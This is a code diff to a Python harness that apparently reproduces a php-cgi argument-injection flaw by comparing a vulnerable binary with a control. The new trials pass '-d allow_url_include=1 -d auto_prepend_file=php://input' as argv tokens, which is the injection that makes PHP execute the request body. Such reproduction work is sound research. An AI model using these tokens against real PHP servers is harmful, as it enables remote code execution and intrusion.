@@ -83,20 +83,17 @@ def main():
 
         # 1. encoded query in env, plain argv: does php ever merge env into argv?
         trial("A1 env=enc, argv=script", vulnerable, [str(SCRIPT)], {**base, "QUERY_STRING": VULN_QUERY}, ORG)
-        # 2. raw argv tokens, '+'-separated, undecoded
-        trial("B1 argv raw tokens", vulnerable, [str(SCRIPT)] + VULN_QUERY.split("+"), {**base}, ORG)
-        # 3. single raw token
-        trial("B2 argv one token", vulnerable, [str(SCRIPT), VULN_QUERY], {**base}, ORG)
-        # 4. server-split + decoded tokens
+        # 2. options BEFORE the script (getopt stops at the first non-option),
+        #    decoded tokens
         decoded = ["-d", "allow_url_include=1", "-d", "auto_prepend_file=php://input"]
-        trial("B3 argv decoded tokens", vulnerable, [str(SCRIPT)] + decoded, {**base}, ORG)
-        # 5. '='-free decoded payload, decoded tokens
-        trial("B4 argv decoded, = free", vulnerable, [str(SCRIPT), "-d", "allow_url_include", "1",
-                                                      "-d", "auto_prepend_file", "php://input"],
+        trial("C1 argv=opts+script (vo)", vulnerable, decoded + [str(SCRIPT)], {**base}, ORG)
+        # 3. same with raw '%'-encoded tokens
+        trial("C2 argv=raw tokens+script", vulnerable, VULN_QUERY.split("+") + [str(SCRIPT)],
               {**base}, ORG)
-        # control differential on the same forms that fired above are re-planned
-        # after the vulnerable form is known.
-        trial("A2 control env=enc", control, [str(SCRIPT)], {**base, "QUERY_STRING": VULN_QUERY}, ORG)
+        # 4. control differential on the decoded form
+        trial("C3 control opts+script", control, decoded + [str(SCRIPT)], {**base}, ORG)
+        # 5. control with the env-carrying encoded query
+        trial("C4 control env=enc", control, [str(SCRIPT)], {**base, "QUERY_STRING": VULN_QUERY}, ORG)
 
 def platform_guard():
     import platform
